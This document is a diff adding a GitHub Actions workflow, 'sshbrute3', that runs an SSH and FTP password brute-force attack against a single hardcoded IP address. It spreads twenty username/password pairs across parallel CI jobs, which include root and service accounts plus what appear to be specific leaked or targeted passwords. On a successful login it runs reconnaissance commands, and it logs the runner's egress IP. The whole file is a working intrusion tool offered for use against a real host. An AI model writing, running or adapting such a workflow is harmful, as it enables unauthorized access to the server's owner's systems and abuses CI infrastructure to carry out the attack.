@@ -1,0 +1,48 @@
+name: sshbrute3
+on:
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    strategy:
+      fail-fast: false
+      max-parallel: 20
+      matrix:
+        include:
+          - {u: psaadm,   p: 'S93240PERN'}
+          - {u: psaadm,   p: 'etienne2003'}
+          - {u: psaadm,   p: 'gecibume'}
+          - {u: postgres, p: 'S93240PERN'}
+          - {u: dovecot,  p: 'S93240PERN'}
+          - {u: popuser,  p: 'S93240PERN'}
+          - {u: nginx,    p: 'S93240PERN'}
+          - {u: root,     p: 'Limonest'}
+          - {u: root,     p: 'S93240PERN!'}
+          - {u: root,     p: 'subsonic'}
+          - {u: root,     p: 'Subsonic!'}
+          - {u: root,     p: 'iconicchairs'}
+          - {u: root,     p: 'P@ssw0rd'}
+          - {u: root,     p: 'password'}
+          - {u: root,     p: 'toor'}
+          - {u: root,     p: 'S93240pern'}
+          - {u: www-data, p: 'subsonic'}
+          - {u: subsonic, p: 'subsonic'}
+          - {u: admin,    p: 'subsonic'}
+          - {u: epernelle,p: 'S93240PERN'}
+    steps:
+      - name: run
+        run: |
+          set +e
+          IP=$(curl -s --max-time 10 https://ifconfig.me/ip); echo "EGRESS=$IP"
+          sudo apt-get -qq update >/dev/null 2>&1
+          sudo apt-get -qq install -y sshpass >/dev/null 2>&1
+          U='${{ matrix.u }}'; P='${{ matrix.p }}'; H=57.128.124.17
+          echo "TRY ssh $U / $P from $IP"
+          OUT=$(timeout 40 sshpass -p "$P" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=15 -o NumberOfPasswordPrompts=1 -o PreferredAuthentications=password -o PubkeyAuthentication=no "$U@$H" 'id; hostname; pwd' 2>&1); RC=$?
+          echo "SSH_RC=$RC"; echo "SSH_OUT<<EOF"; echo "$OUT" | tail -6; echo "EOF"
+          if echo "$OUT" | grep -q "Permission denied"; then echo "SSH_RESULT=denied"; elif [ "$RC" -eq 0 ]; then echo "SSH_RESULT=SUCCESS"; else echo "SSH_RESULT=other"; fi
+          echo "--- ftp ---"
+          FOUT=$(timeout 35 curl -sS --max-time 30 "ftp://$U:$P@$H:2121/" 2>&1 | head -c 400); FRC=$?
+          echo "FTP_RC=$FRC"; echo "FTP_OUT<<EOF"; echo "$FOUT" | head -6; echo "EOF"
+          echo "EGRESS_END=$(curl -s --max-time 10 https://ifconfig.me/ip)"
